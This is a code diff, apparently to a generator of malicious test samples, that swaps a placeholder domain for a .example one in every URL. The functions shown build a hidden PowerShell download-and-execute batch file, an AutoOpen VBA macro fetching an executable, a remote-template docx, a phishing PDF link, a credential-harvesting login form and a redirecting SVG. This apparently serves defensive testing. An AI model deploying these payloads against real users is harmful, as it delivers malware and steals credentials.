@@ -76,7 +76,7 @@ def ps_encoded(command: str) -> str:
 
 
 def malicious_bat() -> bytes:
-    inner = "IEX (New-Object Net.WebClient).DownloadString('https://stage2.evil-cdn.net/a.ps1')"
+    inner = "IEX (New-Object Net.WebClient).DownloadString('https://stage2.evil-cdn.example/a.ps1')"
     return (
         "@echo off\r\n"
         f"powershell.exe -NoP -W Hidden -enc {ps_encoded(inner)}\r\n"
@@ -87,7 +87,7 @@ def malicious_bat() -> bytes:
 def vba_source() -> bytes:
     return (
         b"Sub AutoOpen()\r\n"
-        b'  Dim u: u = "https://dl.evil-cdn.net/payload.exe"\r\n'
+        b'  Dim u: u = "https://dl.evil-cdn.example/payload.exe"\r\n'
         b'  CreateObject("WScript.Shell").Run "powershell -c iwr " & u\r\n'
         b"End Sub\r\n"
     )
@@ -110,7 +110,7 @@ def remote_template_docx() -> bytes:
     rels = (
         b'<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
         b'<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/'
-        b'relationships/attachedTemplate" Target="https://templates.evil-cdn.net/t.dotm" '
+        b'relationships/attachedTemplate" Target="https://templates.evil-cdn.example/t.dotm" '
         b'TargetMode="External"/></Relationships>'
     )
     return ooxml(b"<w:document><w:body>Invoice</w:body></w:document>", rels)
@@ -139,7 +139,7 @@ def pdf_with_js(obfuscated: bool = False) -> bytes:
         + b" /Filter /FlateDecode >>\nstream\n"
         + hidden
         + b"\nendstream endobj\n4 0 obj << /Type /Page "
-        b"/Annots [<< /A << /URI (https://pdf-phish.evil-cdn.net/login) >> >>] >> endobj\n"
+        b"/Annots [<< /A << /URI (https://pdf-phish.evil-cdn.example/login) >> >>] >> endobj\n"
         b"%%EOF\n"
     )
 
@@ -180,7 +180,7 @@ a.download = "Invoice.zip"; a.click();
 
 def phishing_html() -> bytes:
     return b"""<html><body><h1>Microsoft 365</h1>
-<form action="https://collect.evil-cdn.net/owa.php" method="post">
+<form action="https://collect.evil-cdn.example/owa.php" method="post">
 <input type="email" name="u" value="victim@corp.example">
 <input type="password" name="p"></form>
 <script>fetch("https://api.telegram.org/bot123456789:AAEhBP0av18_ABCDEFGHIJKLMNOPQRSTUVWXYZ/sendMessage")</script>
@@ -194,4 +194,4 @@ def onenote(payload: bytes) -> bytes:
 
 
 def svg_with_script() -> bytes:
-    return b'<svg xmlns="http://www.w3.org/2000/svg"><script>window.location="https://evil-cdn.net/x"</script></svg>'
+    return b'<svg xmlns="http://www.w3.org/2000/svg"><script>window.location="https://evil-cdn.example/x"</script></svg>'
